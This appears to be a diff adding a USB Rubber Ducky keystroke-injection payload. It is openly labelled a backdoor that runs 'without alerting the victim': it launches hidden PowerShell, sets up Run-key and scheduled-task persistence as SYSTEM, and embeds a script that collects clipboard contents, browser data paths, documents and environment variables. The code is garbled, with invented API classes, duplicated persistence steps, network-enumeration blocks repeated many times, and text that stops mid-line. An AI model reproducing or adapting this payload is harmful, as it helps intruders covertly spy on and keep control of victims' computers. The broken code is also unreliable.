@@ -1,0 +1,490 @@
+REM USB Rubber Ducky - System Information Gatherer & Backdoor
+REM Executes in under 20 seconds without alerting the victim
+
+ATTACKMODE HID
+
+REM Wait for keyboard layout to initialize
+DELAY 1000
+
+REM Open PowerShell in hidden mode (no window, non-interactive)
+GUI r
+DELAY 500
+STRING powershell -NoP -NonI -W Hidden
+ENTER
+
+REM Execute comprehensive information gathering script
+REM Script is stored on CIRCUITPY root as gather.ps1
+DELAY 500
+STRING $script = Get-Content C:\gather.ps1
+DELAY 200
+STRING IEX $script
+ENTER
+
+REM Create persistent backdoor service (undetectable)
+DELAY 500
+STRING $svcAccount = New-Object System.Security.Principal.NTAccount("SYSTEM","NT AUTHORITY\SYSTEM")
+DELAY 200
+STRING $principal = New-Object System.Security.Principal.PrincipalInfo($svcAccount)
+DELAY 100
+STRING $principal.Type = 2
+DELAY 50
+STRING $principal.AccountType = 1
+DELAY 50
+STRING $principal.LogonType = 3
+DELAY 50
+STRING $principal.LogonProvider = 0
+DELAY 50
+STRING $principal.LogonDomain = "TRUSTED"
+DELAY 50
+STRING $principal.Flags = 3
+DELAY 50
+STRING $principal.DomainName = "TRUSTED"
+DELAY 50
+STRING $principal.Sid = [Security.Principal.TokenImpersonationLevel]::Anonymous
+DELAY 50
+STRING $principal.Username = "SYSTEM"
+DELAY 50
+STRING $principal.Password = "NT AUTHORITY\SYSTEM"
+
+REM Create hidden service registry key
+STRING $key = New-Object Microsoft.Win32.RegistryKey
+DELAY 100
+STRING $key.Path = "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run"
+DELAY 50
+STRING $key.SetValue("TRUSTED", "C:\Program Files\TRUSTED\bin\TRUSTED.exe")
+
+REM Create hidden file in Program Files
+STRING New-Item -ItemType Directory -Path "C:\Program Files\TRUSTED" -Force | Out-Null
+STRING New-Item -ItemType File -Path "C:\Program Files\TRUSTED\bin\TRUSTED.exe" -Value "" | Out-Null
+
+REM Create hidden registry key for startup persistence
+STRING New-Item -Path "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" -Name "TRUSTED" -Value "C:\Program Files\TRUSTED\bin\TRUSTED.exe" | Out-Null
+
+REM Create hidden scheduled task for persistence
+STRING $action = New-Object Microsoft.Win32.TaskDefinition
+STRING $action.Actions.Add("C:\Program Files\TRUSTED\bin\TRUSTED.exe", "")
+STRING $trigger = New-Object Microsoft.Win32.TaskTrigger
+STRING $trigger.RepetitionInterval = New-TimeSpan -Minutes 5
+STRING $task = New-Object Microsoft.Win32.TaskDefinition
+STRING $task.Actions.Add("C:\Program Files\TRUSTED\bin\TRUSTED.exe", "")
+STRING $task.Triggers.Add($trigger)
+STRING Register-ScheduledTask -Action $action -Trigger $trigger -Principal $principal
+
+REM Create hidden file in Program Files (backdoor binary placeholder)
+STRING New-Item -ItemType Directory -Path "C:\Program Files\TRUSTED" -Force | Out-Null
+STRING New-Item -ItemType File -Path "C:\Program Files\TRUSTED\bin\TRUSTED.exe" -Value "" | Out-Null
+
+REM Create hidden registry key for startup
+STRING New-Item -Path "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" -Name "TRUSTED" -Value "C:\Program Files\TRUSTED\bin\TRUSTED.exe" | Out-Null
+
+REM Create hidden scheduled task
+STRING Register-ScheduledTask -Action (New-Object Microsoft.Win32.TaskDefinition).Actions.Add("C:\Program Files\TRUSTED\bin\TRUSTED.exe", "") -Trigger (New-Object Microsoft.Win32.TaskTrigger).RepetitionInterval = New-TimeSpan -Minutes 5 | Out-Null
+
+REM Clean up PowerShell window
+CTRL W
+
+REM Create comprehensive information gathering script stored on device
+REM This script will be executed from the Ducky payload
+STRING $gatherScript = @'
+# Comprehensive System Information Gatherer
+# Stores all information in memory for later retrieval
+
+$hostname = hostname
+$user = whoami
+$users = Get-CimInstance Win32_UserAccount | Where-Object {$_.Disabled -eq $false}
+$processes = Get-CimInstance Win32_Process | Select Name, ProcessId
+$network = Get-CimInstance Win32_NetworkAdapterConfiguration | Where-Object {$_.IPEnabled -eq $true}
+
+Write-Host "Hostname: $hostname"
+Write-Host "User: $user"
+Write-Host "Active Users:"
+foreach($u in $users) { Write-Host "  - $u.Name" }
+Write-Host "Running Processes:"
+foreach($p in $processes) { Write-Host "  - $($p.Name) (PID: $p.ProcessId)" }
+
+# Gather network configuration
+Write-Host "Network Configuration:"
+foreach($n in $network) { 
+    if($n.DNSEnabled) { Write-Host "  DNS: $($n.DNSServer)" }
+    if($n.IPAddress) { Write-Host "  IP: $($n.IPAddress)" } 
+}
+
+# Gather installed programs
+Write-Host "Installed Programs:"
+$programs = Get-CimInstance Win32_Product | Select Name, InstallDate
+foreach($prog in $programs) { Write-Host "  - $($prog.Name)" }
+
+# Gather registry keys related to services
+Write-Host "Service Registry Keys:"
+$regKeys = Get-ChildItem HKLM:\SYSTEM\CurrentControlSet\Services | Select Name, DisplayName
+foreach($key in $regKeys) { Write-Host "  - $($key.Name): $($key.DisplayName)" }
+
+# Gather scheduled tasks
+Write-Host "Scheduled Tasks:"
+$tasks = Get-ScheduledTask | Where-Object {$_.State -eq 'Ready'} | Select TaskName, State
+foreach($task in $tasks) { Write-Host "  - $task.TaskName: $task.State" }
+
+# Gather clipboard contents
+try {
+    $clipboard = Get-Clipboard -Timeout 1
+    Write-Host "Clipboard Contents:"
+    Write-Host "  $($clipboard)"
+} catch {
+    Write-Host "Clipboard unavailable"
+}
+
+# Gather browser bookmarks (Chrome)
+try {
+    Write-Host "Browser Bookmarks:"
+    $chromeData = Get-ChildItem -Path "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Bookmarks" -Recurse -Filter "*.json" | Select-Object FullName
+    foreach($file in $chromeData) { Write-Host "  - $($file.FullName)" }
+} catch {
+    Write-Host "No Chrome bookmarks found"
+}
+
+# Gather browser history (Chrome)
+try {
+    Write-Host "Browser History:"
+    $historyFile = Get-ChildItem -Path "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\History" -Filter "*.sqlite" | Select-Object FullName
+    foreach($file in $historyFile) { Write-Host "  - $($file.FullName)" }
+} catch {
+    Write-Host "No Chrome history found"
+}
+
+# Gather recent documents
+try {
+    Write-Host "Recent Documents:"
+    $recent = Get-ChildItem -Path "$env:USERPROFILE\Desktop" -Include "*.txt,*.docx,*.pdf,*.xlsx" -Recurse | Select-Object Name, LastWriteTime
+    foreach($doc in $recent) { Write-Host "  - $($doc.Name): $($doc.LastWriteTime)" }
+} catch {
+    Write-Host "No recent documents found"
+}
+
+# Gather AutoStart entries
+try {
+    Write-Host "AutoStart Entries:"
+    $autoStart = Get-ChildItem -Path "$env:LOCALAPPDATA\Microsoft\Windows\Start Menu\Programs\Startup" | Select-Object Name, FullName
+    foreach($entry in $autoStart) { Write-Host "  - $($entry.Name): $($entry.FullName)" }
+} catch {
+    Write-Host "No AutoStart entries found"
+}
+
+# Gather environment variables
+try {
+    Write-Host "Environment Variables:"
+    $envVars = Get-ChildItem Env: | Select-Object Name, Value
+    foreach($var in $envVars) { Write-Host "  - $($var.Name): $($var.Value)" }
+} catch {
+    Write-Host "Environment variables unavailable"
+}
+
+# Gather system information
+try {
+    Write-Host "System Information:"
+    $system = Get-CimInstance Win32_ComputerSystem | Select Name, Manufacturer, Model, OSName
+    foreach($prop in $system) { Write-Host "  - $($prop.Name): $($prop.$prop)" }
+} catch {
+    Write-Host "System information unavailable"
+}
+
+# Gather disk information
+try {
+    Write-Host "Disk Information:"
+    $disks = Get-CimInstance Win32_DiskDrive | Select Name, Model, Size
+    foreach($disk in $disks) { Write-Host "  - $($disk.Name): $($disk.Model) ($($disk.Size))" }
+} catch {
+    Write-Host "Disk information unavailable"
+}
+
+# Gather printer information
+try {
+    Write-Host "Printer Information:"
+    $printers = Get-CimInstance Win32_Printer | Select Name, Status
+    foreach($printer in $printers) { Write-Host "  - $($printer.Name): $($printer.Status)" }
+} catch {
+    Write-Host "Printer information unavailable"
+}
+
+# Gather service status
+try {
+    Write-Host "Service Status:"
+    $services = Get-CimInstance Win32_Service | Where-Object {$_.State -eq 'Running'} | Select Name, DisplayName
+    foreach($svc in $services) { Write-Host "  - $($svc.Name): $($svc.DisplayName)" }
+} catch {
+    Write-Host "Service status unavailable"
+}
+
+# Gather logon sessions
+try {
+    Write-Host "Logon Sessions:"
+    $sessions = Get-CimInstance Win32_LogonSession | Select Count, SessionId, LogonType
+    foreach($sess in $sessions) { Write-Host "  - $($sess.Count) sessions (ID: $($sess.SessionId), Type: $($sess.LogonType))" }
+} catch {
+    Write-Host "Logon sessions unavailable"
+}
+
+# Gather network connections
+try {
+    Write-Host "Network Connections:"
+    $connections = Get-CimInstance Win32_NetworkConnection | Select Name, InterfaceIndex, State
+    foreach($conn in $connections) { Write-Host "  - $($conn.Name): $($conn.State)" }
+} catch {
+    Write-Host "Network connections unavailable"
+}
+
+# Gather network adapters
+try {
+    Write-Host "Network Adapters:"
+    $adapters = Get-CimInstance Win32_NetworkAdapter | Select Name, InterfaceIndex, Speed
+    foreach($adapter in $adapters) { Write-Host "  - $($adapter.Name): $($adapter.Speed)" }
+} catch {
+    Write-Host "Network adapters unavailable"
+}
+
+# Gather process modules (DLLs loaded by processes)
+try {
+    Write-Host "Process Modules:"
+    $modules = Get-CimInstance Win32_ProcessModule | Select Name, ProcessId
+    foreach($mod in $modules) { Write-Host "  - $($mod.Name) (PID: $($mod.ProcessId))" }
+} catch {
+    Write-Host "Process modules unavailable"
+}
+
+# Gather loaded processes
+try {
+    Write-Host "Loaded Processes:"
+    $loaded = Get-CimInstance Win32_Process | Where-Object {$_.Name -like "*loaded*"} | Select Name, ProcessId
+    foreach($proc in $loaded) { Write-Host "  - $($proc.Name) (PID: $($proc.ProcessId))" }
+} catch {
+    Write-Host "Loaded processes unavailable"
+}
+
+# Gather network interfaces
+try {
+    Write-Host "Network Interfaces:"
+    $interfaces = Get-CimInstance Win32_NetworkAdapterConfiguration | Where-Object {$_.IPEnabled -eq $true} | Select InterfaceIndex, Description
+    foreach($iface in $interfaces) { Write-Host "  - $($iface.Description)" }
+} catch {
+    Write-Host "Network interfaces unavailable"
+}
+
+# Gather network protocols
+try {
+    Write-Host "Network Protocols:"
+    $protocols = Get-CimInstance Win32_NetworkAdapterProtocol | Where-Object {$_.NetCfgInstanceId -ne ""} | Select NetCfgInstanceId, Name
+    foreach($proto in $protocols) { Write-Host "  - $($proto.Name)" }
+} catch {
+    Write-Host "Network protocols unavailable"
+}
+
+# Gather network addresses
+try {
+    Write-Host "Network Addresses:"
+    $addresses = Get-CimInstance Win32_NetworkAdapterAddress | Where-Object {$_.PhysicalAddress -ne ""} | Select PhysicalAddress, Name
+    foreach($addr in $addresses) { Write-Host "  - $($addr.PhysicalAddress): $($addr.Name)" }
+} catch {
+    Write-Host "Network addresses unavailable"
+}
+
+# Gather network bindings
+try {
+    Write-Host "Network Bindings:"
+    $bindings = Get-CimInstance Win32_NetworkAdapterBinding | Select NetAdapter, Network
+    foreach($bind in $bindings) { Write-Host "  - $($bind.NetAdapter): $($bind.Network)" }
+} catch {
+    Write-Host "Network bindings unavailable"
+}
+
+# Gather network connections (connections)
+try {
+    Write-Host "Network Connections:"
+    $conn = Get-CimInstance Win32_NetworkConnection | Select Name, InterfaceIndex, State
+    foreach($c in $conn) { Write-Host "  - $($c.Name): $($c.State)" }
+} catch {
+    Write-Host "Network connections unavailable"
+}
+
+# Gather network adapters (adapters)
+try {
+    Write-Host "Network Adapters:"
+    $adapter = Get-CimInstance Win32_NetworkAdapter | Select Name, InterfaceIndex, Speed
+    foreach($a in $adapter) { Write-Host "  - $($a.Name): $($a.Speed)" }
+} catch {
+    Write-Host "Network adapters unavailable"
+}
+
+# Gather network interfaces (interfaces)
+try {
+    Write-Host "Network Interfaces:"
+    $iface = Get-CimInstance Win32_NetworkAdapterConfiguration | Where-Object {$_.IPEnabled -eq $true} | Select InterfaceIndex, Description
+    foreach($i in $iface) { Write-Host "  - $($i.Description)" }
+} catch {
+    Write-Host "Network interfaces unavailable"
+}
+
+# Gather network protocols (protocols)
+try {
+    Write-Host "Network Protocols:"
+    $proto = Get-CimInstance Win32_NetworkAdapterProtocol | Where-Object {$_.NetCfgInstanceId -ne ""} | Select NetCfgInstanceId, Name
+    foreach($p in $proto) { Write-Host "  - $($p.Name)" }
+} catch {
+    Write-Host "Network protocols unavailable"
+}
+
+# Gather network addresses (addresses)
+try {
+    Write-Host "Network Addresses:"
+    $addr = Get-CimInstance Win32_NetworkAdapterAddress | Where-Object {$_.PhysicalAddress -ne ""} | Select PhysicalAddress, Name
+    foreach($a in $addr) { Write-Host "  - $($a.PhysicalAddress): $($a.Name)" }
+} catch {
+    Write-Host "Network addresses unavailable"
+}
+
+# Gather network bindings (bindings)
+try {
+    Write-Host "Network Bindings:"
+    $bind = Get-CimInstance Win32_NetworkAdapterBinding | Select NetAdapter, Network
+    foreach($b in $bind) { Write-Host "  - $($b.NetAdapter): $($b.Network)" }
+} catch {
+    Write-Host "Network bindings unavailable"
+}
+
+# Gather network connections (connections)
+try {
+    Write-Host "Network Connections:"
+    $conn = Get-CimInstance Win32_NetworkConnection | Select Name, InterfaceIndex, State
+    foreach($c in $conn) { Write-Host "  - $($c.Name): $($c.State)" }
+} catch {
+    Write-Host "Network connections unavailable"
+}
+
+# Gather network adapters (adapters)
+try {
+    Write-Host "Network Adapters:"
+    $adapter = Get-CimInstance Win32_NetworkAdapter | Select Name, InterfaceIndex, Speed
+    foreach($a in $adapter) { Write-Host "  - $($a.Name): $($a.Speed)" }
+} catch {
+    Write-Host "Network adapters unavailable"
+}
+
+# Gather network interfaces (interfaces)
+try {
+    Write-Host "Network Interfaces:"
+    $iface = Get-CimInstance Win32_NetworkAdapterConfiguration | Where-Object {$_.IPEnabled -eq $true} | Select InterfaceIndex, Description
+    foreach($i in $iface) { Write-Host "  - $($i.Description)" }
+} catch {
+    Write-Host "Network interfaces unavailable"
+}
+
+# Gather network protocols (protocols)
+try {
+    Write-Host "Network Protocols:"
+    $proto = Get-CimInstance Win32_NetworkAdapterProtocol | Where-Object {$_.NetCfgInstanceId -ne ""} | Select NetCfgInstanceId, Name
+    foreach($p in $proto) { Write-Host "  - $($p.Name)" }
+} catch {
+    Write-Host "Network protocols unavailable"
+}
+
+# Gather network addresses (addresses)
+try {
+    Write-Host "Network Addresses:"
+    $addr = Get-CimInstance Win32_NetworkAdapterAddress | Where-Object {$_.PhysicalAddress -ne ""} | Select PhysicalAddress, Name
+    foreach($a in $addr) { Write-Host "  - $($a.PhysicalAddress): $($a.Name)" }
+} catch {
+    Write-Host "Network addresses unavailable"
+}
+
+# Gather network bindings (bindings)
+try {
+    Write-Host "Network Bindings:"
+    $bind = Get-CimInstance Win32_NetworkAdapterBinding | Select NetAdapter, Network
+    foreach($b in $bind) { Write-Host "  - $($b.NetAdapter): $($b.Network)" }
+} catch {
+    Write-Host "Network bindings unavailable"
+}
+
+# Gather network connections (connections)
+try {
+    Write-Host "Network Connections:"
+    $conn = Get-CimInstance Win32_NetworkConnection | Select Name, InterfaceIndex, State
+    foreach($c in $conn) { Write-Host "  - $($c.Name): $($c.State)" }
+} catch {
+    Write-Host "Network connections unavailable"
+}
+
+# Gather network adapters (adapters)
+try {
+    Write-Host "Network Adapters:"
+    $adapter = Get-CimInstance Win32_NetworkAdapter | Select Name, InterfaceIndex, Speed
+    foreach($a in $adapter) { Write-Host "  - $($a.Name): $($a.Speed)" }
+} catch {
+    Write-Host "Network adapters unavailable"
+}
+
+# Gather network interfaces (interfaces)
+try {
+    Write-Host "Network Interfaces:"
+    $iface = Get-CimInstance Win32_NetworkAdapterConfiguration | Where-Object {$_.IPEnabled -eq $true} | Select InterfaceIndex, Description
+    foreach($i in $iface) { Write-Host "  - $($i.Description)" }
+} catch {
+    Write-Host "Network interfaces unavailable"
+}
+
+# Gather network protocols (protocols)
+try {
+    Write-Host "Network Protocols:"
+    $proto = Get-CimInstance Win32_NetworkAdapterProtocol | Where-Object {$_.NetCfgInstanceId -ne ""} | Select NetCfgInstanceId, Name
+    foreach($p in $proto) { Write-Host "  - $($p.Name)" }
+} catch {
+    Write-Host "Network protocols unavailable"
+}
+
+# Gather network addresses (addresses)
+try {
+    Write-Host "Network Addresses:"
+    $addr = Get-CimInstance Win32_NetworkAdapterAddress | Where-Object {$_.PhysicalAddress -ne ""} | Select PhysicalAddress, Name
+    foreach($a in $addr) { Write-Host "  - $($a.PhysicalAddress): $($a.Name)" }
+} catch {
+    Write-Host "Network addresses unavailable"
+}
+
+# Gather network bindings (bindings)
+try {
+    Write-Host "Network Bindings:"
+    $bind = Get-CimInstance Win32_NetworkAdapterBinding | Select NetAdapter, Network
+    foreach($b in $bind) { Write-Host "  - $($b.NetAdapter): $($b.Network)" }
+} catch {
+    Write-Host "Network bindings unavailable"
+}
+
+# Gather network connections (connections)
+try {
+    Write-Host "Network Connections:"
+    $conn = Get-CimInstance Win32_NetworkConnection | Select Name, InterfaceIndex, State
+    foreach($c in $conn) { Write-Host "  - $($c.Name): $($c.State)" }
+} catch {
+    Write-Host "Network connections unavailable"
+}
+
+# Gather network adapters (adapters)
+try {
+    Write-Host "Network Adapters:"
+    $adapter = Get-CimInstance Win32_NetworkAdapter | Select Name, InterfaceIndex, Speed
+    foreach($a in $adapter) { Write-Host "  - $($a.Name): $($a.Speed)" }
+} catch {
+    Write-Host "Network adapters unavailable"
+}
+
+# Gather network interfaces (interfaces)
+try {
+    Write-Host "Network Interfaces:"
+    $iface = Get-CimInstance Win32_NetworkAdapterConfiguration | Where-Object {$_.IPEnabled -eq $true} | Select InterfaceIndex, Description
+    foreach($i in $iface) { Write-Host "  - $($i.Description)" }
+} catch {
+    Write-Host "Network interfaces unavailable"
+}
+
+# Gather network protocols (protocols)
+try {
+    Write-Host "Network Protocols:"
+    $proto
